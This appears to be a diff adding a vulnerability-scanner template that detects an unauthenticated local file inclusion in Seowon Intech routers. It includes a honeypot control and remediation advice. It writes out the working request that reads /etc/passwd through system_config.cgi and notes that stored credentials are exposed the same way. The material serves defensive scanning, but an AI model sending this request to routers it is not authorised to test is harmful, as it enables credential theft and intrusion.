@@ -1,0 +1,98 @@
+# Seowon Intech routers (firmware <= 2.3.9) — local file inclusion in system_config.cgi
+#
+# The web interface of Seowon Intech routers serves any file of the device through the file_name
+# parameter of /cgi-bin/system_config.cgi (btn_type=load), with no login: /etc/passwd and the stored
+# router credentials can be read. No CVE is assigned.
+#
+# Detection (QoD 75): GET /cgi-bin/system_config.cgi?file_name=/etc/passwd&btn_type=load&action=APPLY must
+# return a root account line root:<x>:0:0: . A control request for a random non-existent file name in the
+# same directory must NOT return one (a service that answers every request with a password file is a
+# honeypot, not this bug).
+#
+# The verdict is computed in a script so the account line (it can hold a password hash) is never copied
+# into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_multiple_seowonintech_devices_lfi_06_13.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control (honeypot rejection) and an exact account-line
+# pattern instead of a loose file-content match.
+uid: 01dda45f-6340-4b87-a5d2-a77bc58c15bc
+name: "Seowon Intech router system_config.cgi local file inclusion"
+description: |
+  Detects the unauthenticated local file inclusion in /cgi-bin/system_config.cgi of Seowon Intech
+  routers, whose file_name parameter is opened without restricting it to a directory.
+
+  The test requests system_config.cgi with file_name set to /etc/passwd and reports the finding when
+  the reply holds a root account line of that file. A control request that asks for a random
+  non-existent file must not return such a line, which rules out services that answer everything with a
+  password file. The router's files are only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [seowonintech, router, embedded, lfi, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.seowonintech.co.kr/"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis-" + rand_hex(6) + ".conf" }
+    store_as: q
+
+  - id: init-lfi
+    action: set_var
+    var_name: lfi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: lfi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /cgi-bin/system_config.cgi?file_name=/etc/passwd&btn_type=load&action=APPLY HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: lfi
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'lfi.connected == true && type_of(lfi.banner) == "string" && ereg("root:[^:\\r\\n]*:0:0:", lfi.banner)'
+    send: "GET /cgi-bin/system_config.cgi?file_name=/etc/{{q.ctl}}&btn_type=load&action=APPLY HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  # The verdict is computed here so the account line (it can hold a password hash) is never copied into
+  # the finding: the match below reads a plain boolean.
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'lfi.connected == true && ctl.connected == true && type_of(lfi.banner) == "string" && type_of(ctl.banner) == "string"'
+    code: |
+      #{ ok: ereg("root:[^:\\r\\n]*:0:0:", lfi.banner) && !ereg("root:[^:\\r\\n]*:0:0:", ctl.banner) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Seowon Intech router system_config.cgi local file inclusion"
+        description: "The file_name parameter of /cgi-bin/system_config.cgi on this router returned a root account line for /etc/passwd, while a random file name returned none: any file of the router, including its stored credentials, can be read without a login."
+        remediation: "Install a firmware update from the vendor if one exists, otherwise restrict access to the router web interface to a trusted network; change the router passwords after exposure."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /cgi-bin/system_config.cgi?file_name=/etc/passwd on port {{port}} returned a root account line; a random file name did not"
+      stop: true
